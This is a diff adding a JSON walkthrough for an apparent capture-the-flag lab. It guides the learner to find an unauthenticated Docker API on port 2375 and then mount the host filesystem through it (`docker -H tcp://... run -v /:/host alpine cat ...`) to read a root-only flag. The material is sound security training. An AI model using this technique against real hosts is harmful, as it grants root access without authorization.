@@ -1,0 +1,47 @@
+[
+  {
+    "title": "Check your own access",
+    "cmd": "id",
+    "explain": "You are `assessor`: not root and not in the `docker` group. Anything you reach from here, any user on this host could reach too."
+  },
+  {
+    "title": "See how dockerd was started",
+    "cmd": "ps -ef | grep dockerd",
+    "explain": "The daemon runs as root with `-H tcp://0.0.0.0:2375`: the API listens on every network interface, and there is no `--tlsverify`."
+  },
+  {
+    "title": "Confirm the port is listening",
+    "cmd": "ss -lntp",
+    "explain": "`*:2375` is open on every address. 2375 is Docker's plain-HTTP port (TLS would be 2376)."
+  },
+  {
+    "title": "Read the daemon configuration",
+    "cmd": "cat /etc/docker/daemon.json",
+    "explain": "Note what is missing: no `tlsverify`, no `userns-remap`, no `no-new-privileges`, no log limits. The registry is plain HTTP too."
+  },
+  {
+    "title": "Check who can use the local socket",
+    "cmd": "getent group docker",
+    "explain": "Five accounts are in the `docker` group. Each of them is root-equivalent on this host, because the daemon does whatever they ask as root."
+  },
+  {
+    "title": "Read the benchmark warnings",
+    "cmd": "grep WARN docker-bench.log",
+    "explain": "docker-bench-security lists many WARN lines. Rank them by impact on a build server: the open TCP API matters far more than a missing separate partition."
+  },
+  {
+    "title": "Prove the API is open",
+    "cmd": "curl -s http://10.20.4.15:2375/_ping",
+    "explain": "`OK` with no credentials: the Docker API answers anyone on the network. This is low-impact evidence that changes nothing on the host."
+  },
+  {
+    "title": "Use the daemon over TCP",
+    "cmd": "docker -H tcp://10.20.4.15:2375 ps",
+    "explain": "The local socket refuses you, but over TCP you drive the same root daemon the CI runner uses, with no group membership at all."
+  },
+  {
+    "title": "Read the flag through the daemon",
+    "cmd": "docker -H tcp://10.20.4.15:2375 run --rm -v /:/host alpine cat /host/root/flag.txt",
+    "explain": "The daemon (running as root) mounts the host's `/` into the container for you. The first line of output is the CSL{...} value: paste it into the **Submit flag** box."
+  }
+]
